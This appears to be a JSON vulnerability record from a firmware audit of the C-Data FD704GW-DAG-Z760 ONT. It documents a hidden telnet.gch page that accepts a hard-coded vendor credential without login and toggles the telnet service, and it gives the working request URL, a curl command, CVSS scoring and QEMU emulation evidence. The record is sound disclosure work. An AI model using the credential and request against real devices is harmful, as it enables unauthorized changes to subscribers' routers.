@@ -1,0 +1,48 @@
+{
+  "id": "B13-23",
+  "vendor": "C-Data",
+  "product": "FD704GW-DAG-Z760 (ZXIC CDTSNAND128H ONT, firmware V1.0.9; web server 'Mini web server 2.0 CDATA corp 2017.')",
+  "title": "C-Data FD704GW-DAG-Z760 V1.0.9: hidden page /home/httpd/telnet.gch is dispatched by httpd before login and accepts the hard-coded vendor credential CMCCAdmin / aDm8H%MdA, so an unauthenticated client can set the telnet service flag TS_Enable (GET /usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1&telnet.gch -> 'TelnetSet Success!'); reproduced in full-system QEMU on the unmodified vendor httpd",
+  "cwe": "CWE-798 (Use of Hard-coded Credentials); related: CWE-306 (Missing Authentication for Critical Function), CWE-862 (Missing Authorization)",
+  "cvss31": "5.3 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:L/A:N",
+  "cvss31_score": 5.3,
+  "cvss31_note": "First-order impact only: unauthenticated enabling/disabling of the telnet service (configuration change). Escalation to the vendor CLI through the telnet login was not verified and is not scored. AV:N assumes the web UI is reachable (subscriber LAN by default; WAN-side exposure depends on the device access-control rules, not verified).",
+  "status": "confirmed",
+  "firmware_file": "/home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_13/cdata/ZTE128_EGX_Z_HGU_V1.0.9_210304_1707_X169_SNand_WB.bin",
+  "sha256": "6849c5c9abdd658678645131d6b8e34511f9d356e4a150f63b080a791103dac1",
+  "file_url": "ftp://ftp.ufanet.ru/pub/firmware/C-Data/ONT%20FD704GW-DAG-Z760/ZTE128_EGX_Z_HGU_V1.0.9_210304_1707_X169_SNand_WB.bin",
+  "report_date": "2026-12-29",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3_emulation.png",
+    "image/5.png",
+    "image/4_emulation.png"
+  ],
+  "screenshot_captions": {
+    "image/1.png": "home/httpd/telnet.gch:57-94 (sha256 7cdec613...): switch(usr) case \"CMCCAdmin\" accepts psw == \"aDm8H%MdA\" or the admin password (line 75); flag still 0 -> set_para(TS_Enable,cmd) + set_inst on OBJ_TSERVER_CONF_ID (lines 87-93)",
+    "image/2.png": "home/httpd/public/index.gch:1-70 (sha256 719c6782...): REDIRECT_SCRIPT (the page name) containing \"&telnet.gch\" is mapped to telnet.gch (lines 5-9); case \"telnet.gch\" is imported with no Right==1 test (57-59) while the next group is guarded (60-70)",
+    "image/5.png": "bin/httpd (sha256 526e5663...) script_do_script 0x95c98-0x95d0c (capstone output): REDIRECT_SCRIPT := requested page name, which is why the parameters must sit in the URL path",
+    "image/3_emulation.png": "QEMU full system, unmodified vendor httpd, no cookie: GET /usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1&telnet.gch -> 200 'TelnetSet Success!'; wrong password -> 200 'Sorry,...'; classic /telnet.gch?usr=... form -> 500 Error 1010 at Ln 22; unknown page -> 404",
+    "image/4_emulation.png": "Guest console: vendor log_gch trace (telnet.gch lines 52/70/74) with psw=aDm8H%MdA and the wrong-password control, sha256 of the unmodified vendor files in the guest, and the telnetd listener per stage of run ab4 (listening in every state, i.e. not a usable readback)"
+  },
+  "emulation": {
+    "level": "full_system",
+    "status": "partially_confirmed",
+    "arch": "armel (ARMv7 LE, soft-float, uClibc) on qemu-system-arm -M virt -cpu cortex-a15 with the Debian vmlinuz-6.1.0-50-armmp kernel and an initramfs rebuilt from the firmware's UBIFS rootfs",
+    "command": "bash poc/emu/run.sh <scratch> ubi.bin poc   (ubi.bin = bytes 3842992..28218576 of the firmware; boots QEMU once, then curl -q --globoff --path-as-is -sv -i -H 'Host: 192.168.101.1' http://127.0.0.1:<hostfwd>/usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1&telnet.gch; exact QEMU argv in poc/emu/evidence/poc/qemu.txt)",
+    "observed": "Guest sha256: httpd 526e5663..., telnet.gch 7cdec613..., index.gch 719c6782... (identical to the firmware). Unauthenticated GETs: / -> 200 login page; /usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1&telnet.gch (and literal % form) -> HTTP 200 '<H2>TelnetSet Success!</H2>'; wrong password -> HTTP 200 '<H2>Sorry,Your input is error,please Check!</H2>'; /telnet.gch?usr=... -> HTTP 500 \"Error 1010 before [Ln = 22, Col = 29] on file 'telnet.gch'.\"; /getpage.gch?pid=1002&nextpage=telnet.gch... -> logout form logout_from=login_timeout; /nonexistent.gch -> 404. Guest console: '[webd gch:telnet.gch  Line: 52] ****************************usr=CMCCAdmin psw=aDm8H%MdA cmd=1' (lines 52/70/74) and the same with psw=WrongPass123. Side observation: /getpage.gch?pid=701 -> 200 empty body, pid=700 -> empty reply.",
+    "screenshots": [
+      "image/3_emulation.png",
+      "image/4_emulation.png"
+    ],
+    "reason": "Confirmed: the vendor httpd executes telnet.gch for a client without any session, and only the hard-coded password (or the admin password) passes the check and reaches the success branch that sets TS_Enable. Not confirmed: the effect on the telnet daemon. In runs ab/ab3/ab4 the vendor bin/telnetd listened on 0.0.0.0:23 in every state (before any request, after the wrong-password control, and when restarted after cmd=0 and cmd=1; TS_Enable defaults to 1 in etc/db_tbl_def.xml:2079), so the listener is not a usable readback of the flag in emulation and no telnet session was obtained. Lab prerequisites (RAM initramfs only): rcS without board-driver scripts/mtd10/setmac, stand-in /var/tmp/cdt_custom.config, board-view chroot with ponmode, iptables stubs, httpd started by hand; no vendor binary or page modified.",
+    "evidence": "poc/emu/evidence/{poc,ab,ab3,ab4}/ (qemu.txt, run.json, probes.txt, *.raw/*.log, console.log); scripts poc/emu/run.sh, runvm.py, pon/*.sh",
+    "supersedes": "emulation_evidence/README_run.md (earlier attempt: BootFail, vendor httpd exit 1, no web response)"
+  },
+  "poc": [
+    "poc/poc.sh",
+    "poc/emu/run.sh"
+  ],
+  "notes": "Static re-verification on a fresh ubireader extraction of the firmware: telnet.gch line 72 'case \"CMCCAdmin\":' (offset 0x584), line 75 hard-coded password 'aDm8H%MdA' (offset 0x5fb), line 89 set_para(FP_HANDLE,\"TS_Enable\",cmd) (offset 0x6b1) - consistent with analysis_batch_13/runs/B13-23/report.md issue 2. Corrections to the analysis report / queue note: (1) attacker model is stronger than assumed - no session or CSRF is needed at all (the page is in the no-Right group of public/index.gch:57-59; observed with no cookie), whereas getpage.gch?pid=1002 pages return a login_timeout page; (2) the PoC URL 'telnet.gch?usr=CMCCAdmin&psw=aDm8H%MdA&cmd=1' does not work on this build: httpd sets REDIRECT_SCRIPT to the page name (script_do_script 0x95c98-0x95d0c) so the query-string form aborts with HTTP 500 'Error 1010 before [Ln = 22, Col = 29]'; the working form is the page-name form /usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1&telnet.gch (index.gch:5-9 maps names containing '&telnet.gch' to telnet.gch); (3) the report's issue 4 claim that nothing references handler 0x956b8 is wrong: BL at 0x8c9c0 calls script_do_script 0x956b8, whose pid switch (0x95854-0x9589c) routes pid=700 to 0x9599c and pid=701 to the command handler 0x959f0 - a possible separate finding (unauthenticated pid=701 returned 200 with an empty body in emulation), not analysed here; (4) new observation: TS_Enable defaultVal=1 (etc/db_tbl_def.xml:2079), and the credential strings occur only in telnet.gch. The telnet login (bin/telnetd -> /bin/cliagent, SwitchToShell) and WAN-side reachability of the web UI were not verified; bin/telnetd has no /etc/passwd reference, so the report's RCE upgrade idea via the root hash is unsupported. CVSS reflects the verified first-order impact only. An earlier interrupted run of this job left image/1.png (kept) and a contaminated scratch tree; all other artefacts were regenerated and _work/ removed."
+}
